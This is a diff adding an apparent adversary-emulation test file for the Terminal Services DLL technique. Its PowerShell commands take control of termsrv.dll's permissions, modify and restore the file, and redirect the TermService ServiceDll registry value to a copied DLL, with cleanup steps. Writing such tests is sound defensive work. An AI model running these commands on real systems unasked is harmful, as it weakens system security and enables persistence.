@@ -1,0 +1,59 @@
+technique_id: T1505.005
+name: 'Server Software Component: Terminal Services DLL'
+platform: windows
+tests:
+- name: Simulate Patching termsrv.dll
+  description: 'Simulates patching of termsrv.dll by making a benign change to the
+    file and replacing it with the original afterwards.
+
+    Before we can make the modifications we need to take ownership of the file and
+    grant ourselves the necessary permissions.'
+  command: '$termsrvDll = "C:\Windows\System32\termsrv.dll"
+
+
+    $ACL = Get-Acl $termsrvDll
+
+    $permission = "Administrators","FullControl","Allow"
+
+    $accessRule = New-Object System.Security.AccessControl.FileSystemAccessRule $permission
+
+    $ACL.SetAccessRule($accessRule)
+
+    Set-Acl -Path $termsrvDll -AclObject $ACL
+
+
+    Copy-Item -Path "C:\Windows\System32\termsrv.dll" -Destination "C:\Windows\System32\termsrv_backup.dll"
+    -ErrorAction Ignore
+
+    Add-Content -Path "C:\Windows\System32\termsrv.dll" -Value "`n" -NoNewline -ErrorAction
+    Ignore
+
+    Move-Item -Path "C:\Windows\System32\termsrv_backup.dll" -Destination "C:\Windows\System32\termsrv.dll"
+    -Force -ErrorAction Ignore
+
+    '
+  cleanup: 'Move-Item -Path "C:\Windows\System32\termsrv_backup.dll" -Destination
+    "C:\Windows\System32\termsrv.dll" -Force -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Modify Terminal Services DLL Path
+  description: This native test simulates the modification of the ServiceDll value
+    in HKLM\System\CurrentControlSet\services\TermService\Parameters. This technique
+    may be leveraged by adversaries to establish persistence by loading a patched
+    version of the DLL containing malicious code.
+  command: "$termsrvDll = \"C:\\Windows\\System32\\termsrv.dll\"\n\n$ACL = Get-Acl\
+    \ $termsrvDll\n$permission = \"Administrators\",\"FullControl\",\"Allow\"\n$accessRule\
+    \ = New-Object System.Security.AccessControl.FileSystemAccessRule $permission\n\
+    $ACL.SetAccessRule($accessRule)\nSet-Acl -Path $termsrvDll -AclObject $ACL\n\n\
+    Copy-Item -Path $termsrvDll -Destination \"$HOME\\AtomicTest.dll\"\n\n$newServiceDll\
+    \ = \"$HOME\\AtomicTest.dll\"\n\n$registryPath = \"HKLM:\\System\\CurrentControlSet\\\
+    services\\TermService\\Parameters\"\n\n# Check if the registry key exists\nif\
+    \ (Test-Path -Path $registryPath) {\n    # Modify the ServiceDll value in the\
+    \ registry\n    Set-ItemProperty -Path $registryPath -Name \"ServiceDll\" -Value\
+    \ $newServiceDll\n    Write-Host \"ServiceDll value in the registry has been updated\
+    \ to: $newServiceDll\"\n} else {\n    Write-Host \"Registry key not found. Make\
+    \ sure the 'TermService\\Parameters' key exists.\"\n}"
+  cleanup: Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\services\TermService\Parameters"
+    -Name "ServiceDll" -Value "C:\Windows\System32\termsrv.dll"
+  input_arguments: {}
